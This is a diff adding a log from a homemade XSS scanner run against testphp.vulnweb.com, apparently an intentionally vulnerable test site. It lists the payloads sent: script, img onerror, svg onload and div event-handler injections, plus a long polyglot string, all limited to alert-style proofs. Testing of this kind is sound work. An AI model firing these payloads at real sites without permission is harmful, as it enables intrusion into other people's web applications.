@@ -1,0 +1,45 @@
+_______________________________________ MyXSS scanning report _______________________________________
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: <sCrIpt>alert(1)</ScRipt>
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: <img src=x onerror=alert('XSS');>
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: <svg/onload=alert('XSS')>
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: exotic
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: img
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: <body onload=alert(/XSS/.source)>
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: <script>alert('XSS')</script>
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: html5_tags
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: basic
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: svg
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: ><marquee><img src=x onerror=confirm(1)></marquee>" ></plaintext\></|\><plaintext/onmouseover=prompt(1) ><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->" ></script><script>alert(1)</script>"><img/id="confirm&lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http: //i.imgur.com/P8mL8.jpg">
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload sent: <div onpointerover="alert(45)">MOVE HERE</div>
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: polyglot
+[12:38:15] [VULNERABILITY] Vulnerability. POST form. Payload file: div
+[12:38:24] [VULNERABILITY] ___URL http://testphp.vulnweb.com/login.php scanning conclusion: Found XSS with scan_get_form ___
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: <sCrIpt>alert(1)</ScRipt>
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. At url http://testphp.vulnweb.com/search.php?test=query
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: <div onpointerover="alert(45)">MOVE HERE</div>
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: <img src=x onerror=alert('XSS');>
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: <body onload=alert(/XSS/.source)>
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: <script>alert('XSS')</script>
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: div
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: img
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: html5_tags
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: ><marquee><img src=x onerror=confirm(1)></marquee>" ></plaintext\></|\><plaintext/onmouseover=prompt(1) ><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->" ></script><script>alert(1)</script>"><img/id="confirm&lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http: //i.imgur.com/P8mL8.jpg">
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: exotic
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: basic
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: polyglot
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload sent: <svg/onload=alert('XSS')>
+[12:38:26] [VULNERABILITY] Vulnerability. POST form. Payload file: svg
+[12:38:35] [VULNERABILITY] ___URL http://testphp.vulnweb.com/login.php scanning conclusion: Found XSS with scan_get_form ___
